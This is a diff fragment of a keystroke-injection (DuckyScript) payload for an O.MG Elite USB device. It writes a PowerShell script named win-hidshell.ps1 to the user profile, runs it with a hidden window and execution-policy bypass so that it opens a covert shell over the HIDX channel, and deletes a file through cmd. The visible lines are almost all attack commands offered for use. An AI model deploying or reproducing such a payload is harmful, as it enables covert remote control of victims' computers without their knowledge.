@@ -190,7 +190,7 @@ GUI r
 DELAY 1000
 STRINGLN cmd
 DELAY 1000
-STRINGLN del %USERPROFILE%\#VAR1
+STRINGLN del %USERPROFILE%\win-hidshell.ps1
 STRINGLN notepad.exe&&exit
 DELAY 2000
 END_FUNCTION
@@ -201,23 +201,23 @@ CTRL s
 DELAY 2000
 ALT n
 DELAY 2000
-STRING %USERPROFILE%\#VAR1
+STRING %USERPROFILE%\win-hidshell.ps1
 DELAY 2000
 ENTER
 DELAY 1000
 GUI r
 DELAY 500
-STRINGLN powershell -WindowStyle hidden -w hidden -ep bypass -command "ipmo $env:USERPROFILE\#VAR1; HIDXShell; sleep"
+STRINGLN powershell -WindowStyle Hidden -ep bypass -command "ipmo $env:USERPROFILE\win-hidshell.ps1; HIDXShell; sleep"
 END_FUNCTION
 
 DELAY 2000
-WIN_WRITEFILE(win-hidexfil.ps1)
+WIN_WRITEFILE()
 STRINGLN_BLOCK
 <#
 win-hidshell.ps1
-Authors:  Wasabi (@spiceywasabi), Ø1phor1³(@01p8or13)
-Acknowledgements: rogandawes
-Required Dependencies: Activated HIDX on OMG Elite device
+REM Authors:  Wasabi (@spiceywasabi), Ø1phor1³(@01p8or13)
+REM Acknowledgements: rogandawes
+REM Required Dependencies: Activated HIDX on OMG Elite device
 #>
 
 function HIDXShell {
@@ -409,5 +409,5 @@ namespace omg {
     }
 }
 END_STRINGLN
-WIN_SAVEANDSTARTCMD(win-hidexfil.ps1)
+WIN_SAVEANDSTARTCMD()
 ```
